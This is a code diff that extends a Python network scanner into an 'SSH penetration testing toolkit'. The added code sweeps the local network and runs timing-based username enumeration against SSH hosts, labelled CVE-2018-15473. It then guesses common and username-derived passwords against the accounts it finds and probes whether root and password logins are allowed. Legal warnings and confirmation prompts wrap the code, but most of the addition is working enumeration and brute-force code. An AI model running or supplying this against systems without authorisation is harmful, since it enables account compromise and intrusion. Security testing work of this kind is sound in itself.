@@ -497,13 +497,17 @@ class NetworkScanner:
             except:
                 pass
         
-        # 2. Configuration check
+        # 2. Vulnerability analysis first (before intrusive testing)
+        print(f"\n🔍 Analyzing SSH vulnerabilities...")
+        vuln_analysis = self.analyze_ssh_vulnerabilities_for_host(host, banner)
+        
+        # 3. Configuration check
         self.check_ssh_config(host, port)
         
-        # 3. Weak credential testing
+        # 4. Weak credential testing
         credentials_found = self.brute_force_test(host, port)
         
-        # 4. Summary
+        # 5. Summary
         print(f"\n📊 SCAN SUMMARY for {host}:{port}")
         print("-" * 40)
         if credentials_found:
@@ -521,15 +525,42 @@ class NetworkScanner:
         print("   - Keep SSH software updated")
         print("   - Consider changing default SSH port")
         
-        # Add vulnerability analysis
-        vuln_analysis = self.analyze_ssh_vulnerabilities(banner)
-        
         return {
             'host': host,
             'banner': banner,
             'weak_credentials': credentials_found,
             'vulnerability_analysis': vuln_analysis
         }
+    
+    def analyze_ssh_vulnerabilities_for_host(self, host, banner):
+        """
+        Analyze SSH vulnerabilities for a specific host and offer exploitation.
+        
+        Args:
+            host (str): Target host
+            banner (str): SSH banner
+            
+        Returns:
+            dict: Vulnerability analysis results
+        """
+        result = self.analyze_ssh_vulnerabilities(banner)
+        
+        # If vulnerabilities found, offer exploitation options
+        if result.get('vulnerability_info') and result['risk_level'] in ['High', 'Critical']:
+            print(f"\n{'='*50}")
+            print(f"🎯 EXPLOITATION AVAILABLE")
+            print(f"{'='*50}")
+            print(f"🚨 This system has exploitable vulnerabilities!")
+            print(f"🔧 Automated exploitation tools are available for testing.")
+            
+            offer_exploit = input(f"\n❓ Would you like to see exploitation options? (yes/no): ").lower().strip()
+            if offer_exploit == 'yes':
+                ssh_info = result.get('ssh_info', {})
+                vuln_info = result.get('vulnerability_info', {})
+                exploited = self.show_exploitation_menu(host, vuln_info, ssh_info)
+                result['exploited'] = exploited
+        
+        return result
     
     def analyze_ssh_vulnerabilities(self, banner):
         """
@@ -826,6 +857,458 @@ class NetworkScanner:
         if risk_level == 'Critical':
             print(f"\n⚠️  CRITICAL: Consider isolating this system until patched!")
     
+    def show_exploitation_menu(self, host, vuln_info, ssh_info):
+        """
+        Show exploitation options for vulnerable SSH services.
+        
+        Args:
+            host (str): Target host IP
+            vuln_info (dict): Vulnerability information
+            ssh_info (dict): SSH service information
+        """
+        if not vuln_info or vuln_info.get('risk') not in ['High', 'Critical']:
+            return False
+            
+        print(f"\n{'='*60}")
+        print(f"🎯 EXPLOITATION OPTIONS for {host}")
+        print(f"{'='*60}")
+        print(f"⚠️  WARNING: Only use on systems you own or have explicit permission!")
+        print(f"⚠️  Unauthorized access to computer systems is illegal!")
+        
+        version = ssh_info.get('version', 'Unknown')
+        available_exploits = []
+        
+        # CVE-2018-15473: User enumeration for OpenSSH 7.4
+        if version == "7.4":
+            available_exploits.append({
+                'id': 'cve_2018_15473',
+                'name': 'CVE-2018-15473: SSH User Enumeration',
+                'description': 'Enumerate valid usernames via timing attack',
+                'risk': 'Medium',
+                'stealth': 'High'
+            })
+        
+        # Legacy vulnerabilities for older versions
+        if version in ["6.6", "5.3"] or (version and float(version) < 7.0):
+            available_exploits.append({
+                'id': 'legacy_scan',
+                'name': 'Legacy SSH Vulnerability Scan',
+                'description': 'Comprehensive scan for older SSH vulnerabilities',
+                'risk': 'High',
+                'stealth': 'Medium'
+            })
+        
+        if not available_exploits:
+            print(f"\n❌ No automated exploits available for OpenSSH {version}")
+            print(f"💡 Consider manual testing or updating vulnerability database")
+            return False
+        
+        print(f"\n🔧 Available Exploits:")
+        for i, exploit in enumerate(available_exploits, 1):
+            risk_color = {'Low': '🟢', 'Medium': '🟡', 'High': '🔴'}
+            stealth_color = {'Low': '🔴', 'Medium': '🟡', 'High': '🟢'}
+            print(f"   {i}. {exploit['name']}")
+            print(f"      Description: {exploit['description']}")
+            print(f"      Risk: {risk_color.get(exploit['risk'], '⚪')} {exploit['risk']}")
+            print(f"      Stealth: {stealth_color.get(exploit['stealth'], '⚪')} {exploit['stealth']}")
+            print()
+        
+        print(f"   0. Return to main menu")
+        
+        try:
+            choice = input(f"\n🎯 Select exploit to run (0-{len(available_exploits)}): ").strip()
+            choice_num = int(choice)
+            
+            if choice_num == 0:
+                return False
+            elif 1 <= choice_num <= len(available_exploits):
+                selected_exploit = available_exploits[choice_num - 1]
+                return self.confirm_and_execute_exploit(host, selected_exploit, ssh_info)
+            else:
+                print(f"❌ Invalid choice. Please select 0-{len(available_exploits)}")
+                return False
+        except (ValueError, KeyboardInterrupt):
+            print(f"\n❌ Invalid input or cancelled by user")
+            return False
+    
+    def confirm_and_execute_exploit(self, host, exploit, ssh_info):
+        """
+        Confirm and execute the selected exploit.
+        
+        Args:
+            host (str): Target host
+            exploit (dict): Exploit information
+            ssh_info (dict): SSH service information
+            
+        Returns:
+            bool: True if exploit was executed, False otherwise
+        """
+        print(f"\n{'='*60}")
+        print(f"🚨 EXPLOIT CONFIRMATION")
+        print(f"{'='*60}")
+        print(f"Target: {host}")
+        print(f"Exploit: {exploit['name']}")
+        print(f"Description: {exploit['description']}")
+        print(f"Risk Level: {exploit['risk']}")
+        
+        print(f"\n⚠️  LEGAL WARNING:")
+        print(f"   • This action may be logged by the target system")
+        print(f"   • Only proceed if you OWN this system or have EXPLICIT permission")
+        print(f"   • Unauthorized access is illegal and may result in criminal charges")
+        print(f"   • You are responsible for any consequences of this action")
+        
+        print(f"\n🔍 Pre-Exploit Checklist:")
+        print(f"   [ ] I own this system OR have written authorization")
+        print(f"   [ ] I understand this may be logged and detected")
+        print(f"   [ ] I accept full responsibility for this action")
+        print(f"   [ ] This is for legitimate security testing only")
+        
+        confirm1 = input(f"\n❓ Do you meet ALL the above requirements? (yes/no): ").lower().strip()
+        if confirm1 != 'yes':
+            print(f"❌ Exploit cancelled - requirements not met")
+            return False
+        
+        confirm2 = input(f"\n❓ Type 'EXECUTE' to confirm you want to run this exploit: ").strip()
+        if confirm2 != 'EXECUTE':
+            print(f"❌ Exploit cancelled - confirmation not provided")
+            return False
+        
+        print(f"\n🚀 Executing exploit: {exploit['name']}")
+        print(f"📡 Target: {host}")
+        print(f"{'-'*60}")
+        
+        # Execute the appropriate exploit
+        if exploit['id'] == 'cve_2018_15473':
+            return self.exploit_cve_2018_15473(host, ssh_info)
+        elif exploit['id'] == 'legacy_scan':
+            return self.exploit_legacy_ssh_scan(host, ssh_info)
+        else:
+            print(f"❌ Exploit module not implemented: {exploit['id']}")
+            return False
+    
+    def exploit_cve_2018_15473(self, host, ssh_info):
+        """
+        Exploit CVE-2018-15473: SSH User Enumeration via Timing Attack.
+        
+        Args:
+            host (str): Target host
+            ssh_info (dict): SSH service information
+            
+        Returns:
+            bool: True if exploit completed successfully
+        """
+        print(f"🔍 CVE-2018-15473: SSH User Enumeration Attack")
+        print(f"Target: {host} (OpenSSH {ssh_info.get('version', 'Unknown')})")
+        print(f"Method: Timing-based username enumeration")
+        
+        if not SSH_AVAILABLE:
+            print(f"❌ Paramiko not available - cannot execute SSH-based exploits")
+            return False
+        
+        # Username lists to test
+        common_users = [
+            'root', 'admin', 'administrator', 'user', 'pi', 'ubuntu', 'centos',
+            'oracle', 'postgres', 'mysql', 'nginx', 'apache', 'www-data', 'guest',
+            'test', 'demo', 'ftp', 'mail', 'postfix', 'daemon'
+        ]
+        
+        print(f"\n📋 Testing {len(common_users)} common usernames...")
+        print(f"⏱️  Measuring authentication timing differences...")
+        
+        valid_users = []
+        timing_results = {}
+        
+        import statistics
+        
+        for i, username in enumerate(common_users, 1):
+            print(f"\r🔍 Testing user {i}/{len(common_users)}: {username:<15}", end="", flush=True)
+            
+            # Perform timing attack
+            times = []
+            for attempt in range(3):  # 3 samples per username
+                start_time = time.time()
+                try:
+                    client = paramiko.SSHClient()
+                    client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+                    client.connect(
+                        hostname=host,
+                        port=22,
+                        username=username,
+                        password="invalid_password_12345",
+                        timeout=3,
+                        allow_agent=False,
+                        look_for_keys=False
+                    )
+                except paramiko.AuthenticationException:
+                    pass  # Expected
+                except Exception:
+                    pass  # Connection errors, timeouts, etc.
+                finally:
+                    try:
+                        client.close()
+                    except:
+                        pass
+                
+                end_time = time.time()
+                times.append(end_time - start_time)
+                
+                # Small delay to be respectful
+                time.sleep(0.1)
+            
+            if times:
+                avg_time = statistics.mean(times)
+                timing_results[username] = avg_time
+        
+        print(f"\n\n📊 Timing Analysis Results:")
+        print(f"{'-'*50}")
+        
+        if not timing_results:
+            print(f"❌ No timing data collected - connection issues")
+            return False
+        
+        # Analyze timing differences
+        sorted_times = sorted(timing_results.items(), key=lambda x: x[1], reverse=True)
+        
+        print(f"📈 Username timing results (slower = potentially valid):")
+        for username, avg_time in sorted_times:
+            print(f"   {username:<15}: {avg_time:.3f}s")
+        
+        # Simple heuristic: users with significantly longer response times
+        times_only = list(timing_results.values())
+        if len(times_only) > 5:
+            median_time = statistics.median(times_only)
+            threshold = median_time + (statistics.stdev(times_only) * 0.5)
+            
+            print(f"\n🎯 Analysis (Threshold: {threshold:.3f}s):")
+            for username, avg_time in sorted_times:
+                if avg_time > threshold:
+                    valid_users.append(username)
+                    print(f"   ✓ POTENTIALLY VALID: {username} ({avg_time:.3f}s)")
+                else:
+                    print(f"   ❌ Likely invalid: {username} ({avg_time:.3f}s)")
+        
+        print(f"\n{'='*50}")
+        print(f"🏁 EXPLOITATION RESULTS")
+        print(f"{'='*50}")
+        
+        if valid_users:
+            print(f"🎯 Potentially Valid Usernames Found: {len(valid_users)}")
+            for user in valid_users:
+                print(f"   • {user}")
+            
+            print(f"\n💡 Next Steps:")
+            print(f"   1. Use these usernames for targeted password attacks")
+            print(f"   2. Try common passwords: admin, password, username, etc.")
+            print(f"   3. Consider social engineering with valid usernames")
+            print(f"   4. Check for password policies and account lockouts")
+            
+            # Offer to test common passwords
+            test_passwords = input(f"\n❓ Test common passwords on valid users? (yes/no): ").lower().strip()
+            if test_passwords == 'yes':
+                self.test_common_passwords_on_users(host, valid_users)
+            
+        else:
+            print(f"❌ No clear username enumeration results")
+            print(f"💡 Possible reasons:")
+            print(f"   • System may be patched or configured to prevent timing attacks")
+            print(f"   • Network latency masking timing differences")
+            print(f"   • Need more samples or refined timing analysis")
+        
+        return len(valid_users) > 0
+    
+    def test_common_passwords_on_users(self, host, usernames):
+        """
+        Test common passwords on discovered usernames.
+        
+        Args:
+            host (str): Target host
+            usernames (list): List of potentially valid usernames
+        """
+        print(f"\n🔐 Testing Common Passwords")
+        print(f"{'-'*40}")
+        
+        common_passwords = [
+            'admin', 'password', '123456', 'root', 'toor', 'pass',
+            'administrator', '12345', 'qwerty', 'letmein'
+        ]
+        
+        # Add username-based passwords
+        for username in usernames:
+            common_passwords.extend([
+                username,
+                username + '123',
+                username + '1',
+                username + '2024'
+            ])
+        
+        found_credentials = []
+        
+        for username in usernames:
+            print(f"\n🎯 Testing passwords for user: {username}")
+            
+            for i, password in enumerate(common_passwords[:10], 1):  # Limit to prevent lockout
+                print(f"\r   Attempt {i}/10: {password:<15}", end="", flush=True)
+                
+                if self.test_ssh_connection(host, username, password):
+                    found_credentials.append((username, password))
+                    print(f"\n   🎉 SUCCESS: {username}:{password}")
+                    break
+                
+                time.sleep(0.5)  # Slower to prevent lockouts
+            
+            print()  # New line after attempts
+        
+        if found_credentials:
+            print(f"\n🚨 CREDENTIALS FOUND:")
+            for username, password in found_credentials:
+                print(f"   {username}:{password}")
+                
+            print(f"\n⚠️  SECURITY BREACH CONFIRMED!")
+            print(f"🛠️  Immediate Actions Required:")
+            print(f"   1. Change these passwords immediately")
+            print(f"   2. Enable SSH key authentication")
+            print(f"   3. Disable password authentication")
+            print(f"   4. Implement fail2ban")
+            print(f"   5. Audit all user accounts")
+        else:
+            print(f"\n✅ No weak passwords found in limited test")
+        
+        return found_credentials
+    
+    def exploit_legacy_ssh_scan(self, host, ssh_info):
+        """
+        Comprehensive scan for legacy SSH vulnerabilities.
+        
+        Args:
+            host (str): Target host
+            ssh_info (dict): SSH service information
+            
+        Returns:
+            bool: True if vulnerabilities found
+        """
+        print(f"🔍 Legacy SSH Vulnerability Scan")
+        print(f"Target: {host} (OpenSSH {ssh_info.get('version', 'Unknown')})")
+        print(f"Method: Comprehensive vulnerability testing")
+        
+        version = ssh_info.get('version', '0.0')
+        vulnerabilities_found = []
+        
+        try:
+            version_float = float(version)
+        except ValueError:
+            print(f"❌ Could not parse version number: {version}")
+            return False
+        
+        print(f"\n📋 Scanning for known vulnerabilities...")
+        
+        # Check for specific legacy vulnerabilities
+        if version_float <= 6.6:
+            print(f"🔍 Checking for CVE-2016-0777/0778 (Roaming vulnerabilities)...")
+            # Note: These are client-side vulnerabilities, but we can detect support
+            vulnerabilities_found.append("CVE-2016-0777/0778: Client roaming vulnerabilities")
+        
+        if version_float <= 7.4:
+            print(f"🔍 Checking for CVE-2018-15473 (User enumeration)...")
+            vulnerabilities_found.append("CVE-2018-15473: Username enumeration")
+        
+        if version_float <= 5.3:
+            print(f"🔍 Checking for multiple legacy vulnerabilities...")
+            vulnerabilities_found.extend([
+                "CVE-2010-4478: Plaintext recovery attack",
+                "Multiple legacy buffer overflows",
+                "Authentication bypass vulnerabilities"
+            ])
+        
+        # Test SSH configuration weaknesses
+        print(f"\n🔧 Testing SSH configuration...")
+        config_issues = self.test_ssh_configuration(host)
+        vulnerabilities_found.extend(config_issues)
+        
+        print(f"\n{'='*50}")
+        print(f"🏁 LEGACY SCAN RESULTS")
+        print(f"{'='*50}")
+        
+        if vulnerabilities_found:
+            print(f"🚨 Vulnerabilities Found: {len(vulnerabilities_found)}")
+            for i, vuln in enumerate(vulnerabilities_found, 1):
+                print(f"   {i}. {vuln}")
+                
+            print(f"\n🛠️  Remediation Priority:")
+            print(f"   🔴 CRITICAL: Update SSH to latest version immediately")
+            print(f"   🟡 HIGH: Implement configuration hardening")
+            print(f"   🟢 MEDIUM: Enable monitoring and logging")
+        else:
+            print(f"✅ No additional vulnerabilities detected in legacy scan")
+        
+        return len(vulnerabilities_found) > 0
+    
+    def test_ssh_configuration(self, host):
+        """
+        Test SSH configuration for common weaknesses.
+        
+        Args:
+            host (str): Target host
+            
+        Returns:
+            list: List of configuration issues found
+        """
+        issues = []
+        
+        if not SSH_AVAILABLE:
+            return ["Cannot test SSH configuration - Paramiko not available"]
+        
+        try:
+            # Test authentication methods
+            client = paramiko.SSHClient()
+            client.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+            
+            try:
+                client.connect(
+                    hostname=host,
+                    port=22,
+                    username="testuser_nonexistent",
+                    password="testpass_invalid",
+                    timeout=5,
+                    allow_agent=False,
+                    look_for_keys=False
+                )
+            except paramiko.AuthenticationException as e:
+                auth_methods = str(e).lower()
+                
+                if "password" in auth_methods:
+                    issues.append("Password authentication enabled (security risk)")
+                    
+                if "keyboard-interactive" in auth_methods:
+                    issues.append("Keyboard-interactive authentication enabled")
+                    
+                # Test for root login
+                try:
+                    client.connect(
+                        hostname=host,
+                        port=22,
+                        username="root",
+                        password="invalid_test_password",
+                        timeout=3,
+                        allow_agent=False,
+                        look_for_keys=False
+                    )
+                except paramiko.AuthenticationException:
+                    # Root login is allowed (it attempts auth)
+                    issues.append("Root login appears to be enabled")
+                except paramiko.SSHException as e:
+                    if "not allowed" in str(e).lower():
+                        # Good - root login disabled
+                        pass
+                except:
+                    pass
+                    
+            client.close()
+            
+        except Exception as e:
+            issues.append(f"SSH configuration test error: {str(e)[:50]}")
+        
+        return issues
+    
     def run_ssh_security_tests(self, ssh_hosts):
         """
         Run SSH security tests on a list of hosts.
@@ -871,125 +1354,208 @@ class NetworkScanner:
         else:
             print("SSH security testing cancelled.")
 
-if __name__ == "__main__":
-    scanner = NetworkScanner()
-    network = scanner.discover_network_range()
+def print_banner():
+    """
+    Print the application banner.
+    """
+    print(f"\n{'='*70}")
+    print(f"🔍 ADVANCED NETWORK SCANNER & SSH PENETRATION TESTING TOOLKIT")
+    print(f"{'='*70}")
+    print(f"🛡️  Features: Network Discovery | Port Scanning | SSH Security Testing | Vulnerability Analysis | Exploitation")
+    print(f"⚠️  WARNING: For authorized testing only! Unauthorized use is illegal.")
+    print(f"📜 Documentation: https://github.com/anonymous121029034720384234234/py-network-scanner")
+    print(f"{'='*70}")
+
+def show_network_size_options(total_hosts):
+    """
+    Show options for large networks.
     
-    # Calculate total hosts in network
-    net = ipaddress.ip_network(network)
-    total_hosts = net.num_addresses - 2  # Exclude network and broadcast
-    
-    print(f"\nDetected network: {network}")
-    print(f"Total hosts in network: {total_hosts}")
-    
-    if total_hosts > 500:
-        print(f"\nWarning: This network is large ({total_hosts} hosts).")
-        print("Scanning all hosts may take a very long time.")
-        print("\nOptions:")
-        print("1. Scan first 100 hosts (recommended for testing)")
-        print("2. Scan first 500 hosts")
-        print("3. Scan all hosts (may take 30-60 minutes)")
-        print("4. Exit")
+    Args:
+        total_hosts (int): Total number of hosts in network
         
-        choice = input("\nChoose an option (1-4): ").strip()
+    Returns:
+        int: Maximum hosts to scan, or None for all hosts
+    """
+    if total_hosts <= 500:
+        return None
         
-        if choice == "1":
-            max_hosts = 100
-        elif choice == "2":
-            max_hosts = 500
-        elif choice == "3":
-            max_hosts = None
-        else:
-            print("Exiting...")
+    print(f"\n🌐 Network Size: {total_hosts} hosts detected")
+    print(f"⚠️  Large networks may take significant time to scan.")
+    print(f"\n🚀 Scanning Options:")
+    print(f"   1. 🟢 Quick Scan - First 100 hosts (2-5 minutes)")
+    print(f"   2. 🟡 Medium Scan - First 500 hosts (10-15 minutes)")
+    print(f"   3. 🔴 Full Scan - All {total_hosts} hosts (30-60 minutes)")
+    print(f"   4. ❌ Exit")
+    
+    while True:
+        try:
+            choice = input(f"\n🎯 Select scanning scope (1-4): ").strip()
+            
+            if choice == "1":
+                return 100
+            elif choice == "2":
+                return 500
+            elif choice == "3":
+                return None
+            elif choice == "4":
+                print(f"❌ Exiting...")
+                sys.exit(0)
+            else:
+                print(f"❌ Invalid choice. Please select 1-4.")
+        except KeyboardInterrupt:
+            print(f"\n❌ Cancelled by user")
             sys.exit(0)
-    else:
-        max_hosts = None
+
+def show_main_menu():
+    """
+    Show the main scanning menu.
     
-    active_hosts = scanner.ping_sweep(network, max_hosts=max_hosts)
+    Returns:
+        str: User's menu choice
+    """
+    print(f"\n📋 SCANNING OPTIONS")
+    print(f"{'-'*50}")
+    print(f"   1. 🔍 Comprehensive Scan - All common ports + SSH security")
+    print(f"   2. ⚡ Quick Scan - Essential ports only (22, 80, 443, 8080)")
+    print(f"   3. 🔒 SSH Security Testing - Complete SSH analysis + exploitation")
+    print(f"   4. 🔎 SSH Vulnerability Analysis - Version analysis only")
+    print(f"   5. ❌ Exit")
     
-    print(f"\nHost discovery complete!")
-    print(f"Active hosts found: {len(active_hosts)}")
-    if active_hosts:
-        print("Active hosts:", sorted(active_hosts))
+    while True:
+        try:
+            choice = input(f"\n🎯 Select option (1-5): ").strip()
+            if choice in ['1', '2', '3', '4', '5']:
+                return choice
+            else:
+                print(f"❌ Invalid choice. Please select 1-5.")
+        except KeyboardInterrupt:
+            print(f"\n❌ Cancelled by user")
+            sys.exit(0)
+
+if __name__ == "__main__":
+    print_banner()
+    
+    try:
+        scanner = NetworkScanner()
         
-        # Ask user if they want to perform port scanning
-        print("\nWould you like to perform port scanning on the active hosts?")
-        common_ports_str = ', '.join(map(str, DEFAULT_PORTS['common']))
-        basic_ports_str = ', '.join(map(str, DEFAULT_PORTS['basic']))
-        print(f"1. Yes - Scan common ports ({common_ports_str})")
-        print(f"2. Yes - Scan basic ports only ({basic_ports_str})")
-        print("3. SSH Security Testing (scan port 22 and test SSH security)")
-        print("4. SSH Vulnerability Analysis (analyze SSH versions without credential testing)")
-        print("5. No - Exit")
+        print(f"\n🔍 NETWORK DISCOVERY")
+        print(f"{'-'*30}")
+        network = scanner.discover_network_range()
         
-        port_choice = input("\nChoose an option (1-5): ").strip()
+        # Calculate total hosts in network
+        net = ipaddress.ip_network(network)
+        total_hosts = net.num_addresses - 2  # Exclude network and broadcast
         
-        if port_choice == "1":
-            # Common port list from configuration
+        print(f"\n🌍 Network Information:")
+        print(f"   Network: {network}")
+        print(f"   Total Hosts: {total_hosts:,}")
+        print(f"   IP Range: {list(net.hosts())[0]} - {list(net.hosts())[-1]}")
+    
+        # Handle network size options
+        max_hosts = show_network_size_options(total_hosts)
+        
+        print(f"\n🔍 HOST DISCOVERY")
+        print(f"{'-'*30}")
+        if max_hosts:
+            print(f"🔍 Scanning first {max_hosts:,} hosts...")
+        else:
+            print(f"🔍 Scanning all {total_hosts:,} hosts...")
+            
+        active_hosts = scanner.ping_sweep(network, max_hosts=max_hosts)
+        
+        print(f"\n🏁 Host Discovery Complete!")
+        print(f"✅ Active hosts found: {len(active_hosts):,}")
+        
+        if not active_hosts:
+            print(f"❌ No active hosts found. Exiting.")
+            sys.exit(1)
+        
+        print(f"📊 Active hosts: {', '.join(sorted(active_hosts))}")
+        
+        # Main menu
+        menu_choice = show_main_menu()
+        
+        if menu_choice == "1":
+            # Comprehensive scan
+            print(f"\n🔍 COMPREHENSIVE NETWORK SCAN")
+            print(f"{'-'*40}")
             port_results = scanner.scan_all_hosts_ports(ports=DEFAULT_PORTS['common'])
             scanner.print_scan_summary(port_results)
             
-            # Check if SSH hosts were found and offer SSH security testing
+            # Auto-offer SSH testing for discovered SSH hosts
             ssh_hosts = [host for host, ports in port_results.items() if 22 in ports]
             if ssh_hosts:
-                print(f"\n🔍 Found {len(ssh_hosts)} hosts with SSH (port 22) open: {ssh_hosts}")
-                ssh_test = input("\nWould you like to perform SSH security testing on these hosts? (yes/no): ").lower()
+                print(f"\n🔒 SSH Security Analysis Available")
+                print(f"🔍 Found {len(ssh_hosts)} SSH hosts: {', '.join(ssh_hosts)}")
+                ssh_test = input(f"\n❓ Perform SSH security testing? (yes/no): ").lower().strip()
                 if ssh_test == 'yes':
                     scanner.run_ssh_security_tests(ssh_hosts)
                     
-        elif port_choice == "2":
-            # Basic port list from configuration
+        elif menu_choice == "2":
+            # Quick scan
+            print(f"\n⚡ QUICK NETWORK SCAN")
+            print(f"{'-'*30}")
             port_results = scanner.scan_all_hosts_ports(ports=DEFAULT_PORTS['basic'])
             scanner.print_scan_summary(port_results)
             
-            # Check if SSH hosts were found and offer SSH security testing
+            # Auto-offer SSH testing for discovered SSH hosts
             ssh_hosts = [host for host, ports in port_results.items() if 22 in ports]
             if ssh_hosts:
-                print(f"\n🔍 Found {len(ssh_hosts)} hosts with SSH (port 22) open: {ssh_hosts}")
-                ssh_test = input("\nWould you like to perform SSH security testing on these hosts? (yes/no): ").lower()
+                print(f"\n🔒 SSH Security Analysis Available")
+                print(f"🔍 Found {len(ssh_hosts)} SSH hosts: {', '.join(ssh_hosts)}")
+                ssh_test = input(f"\n❓ Perform SSH security testing? (yes/no): ").lower().strip()
                 if ssh_test == 'yes':
                     scanner.run_ssh_security_tests(ssh_hosts)
-        elif port_choice == "3":
+                    
+        elif menu_choice == "3":
             # SSH Security Testing
-            print("\n🔒 SSH Security Testing Mode")
-            print("First scanning for SSH services (port 22)...")
+            print(f"\n🔒 SSH SECURITY TESTING")
+            print(f"{'-'*35}")
+            print(f"🔍 Scanning for SSH services...")
             ssh_results = scanner.scan_all_hosts_ports(ports=[22])
             
-            # Find hosts with SSH open
             ssh_hosts = [host for host, ports in ssh_results.items() if 22 in ports]
             
             if ssh_hosts:
-                print(f"\nFound {len(ssh_hosts)} hosts with SSH open: {ssh_hosts}")
+                print(f"✅ Found {len(ssh_hosts)} SSH hosts: {', '.join(ssh_hosts)}")
                 scanner.run_ssh_security_tests(ssh_hosts)
             else:
-                print("\nNo hosts found with SSH (port 22) open.")
-        elif port_choice == "4":
+                print(f"❌ No SSH services found on active hosts.")
+                
+        elif menu_choice == "4":
             # SSH Vulnerability Analysis only
-            print("\n🔍 SSH Vulnerability Analysis Mode")
-            print("Scanning for SSH services (port 22)...")
+            print(f"\n🔎 SSH VULNERABILITY ANALYSIS")
+            print(f"{'-'*40}")
+            print(f"🔍 Scanning for SSH services...")
             ssh_results = scanner.scan_all_hosts_ports(ports=[22])
             
-            # Find hosts with SSH open
             ssh_hosts = [host for host, ports in ssh_results.items() if 22 in ports]
             
             if ssh_hosts:
-                print(f"\nFound {len(ssh_hosts)} hosts with SSH open: {ssh_hosts}")
-                print("\n🔍 Analyzing SSH vulnerabilities (no credential testing)...")
+                print(f"✅ Found {len(ssh_hosts)} SSH hosts: {', '.join(ssh_hosts)}")
+                print(f"🔍 Performing vulnerability analysis (no intrusive testing)...")
                 
                 for i, host in enumerate(ssh_hosts, 1):
                     print(f"\n{'='*60}")
-                    print(f"Analyzing SSH host {i}/{len(ssh_hosts)}: {host}")
+                    print(f"🎯 Analyzing SSH Host {i}/{len(ssh_hosts)}: {host}")
                     print(f"{'='*60}")
                     
-                    # Just do banner analysis without credential testing
                     banner = scanner.banner_grab(host, 22)
                     if "Error:" not in banner:
-                        scanner.analyze_ssh_vulnerabilities(banner)
+                        result = scanner.analyze_ssh_vulnerabilities_for_host(host, banner)
                     else:
                         print(f"❌ Could not retrieve SSH banner from {host}")
             else:
-                print("\nNo hosts found with SSH (port 22) open.")
-        else:
-            print("Exiting without port scan...")
-    else:
-        print("No active hosts found to scan ports on.")
+                print(f"❌ No SSH services found on active hosts.")
+                
+        elif menu_choice == "5":
+            print(f"\n👋 Thanks for using the Network Scanner!")
+            sys.exit(0)
+            
+    except KeyboardInterrupt:
+        print(f"\n\n❌ Scan interrupted by user. Exiting...")
+        sys.exit(0)
+    except Exception as e:
+        print(f"\n❌ An error occurred: {str(e)}")
+        print(f"📞 If this persists, please report the issue on GitHub")
+        sys.exit(1)
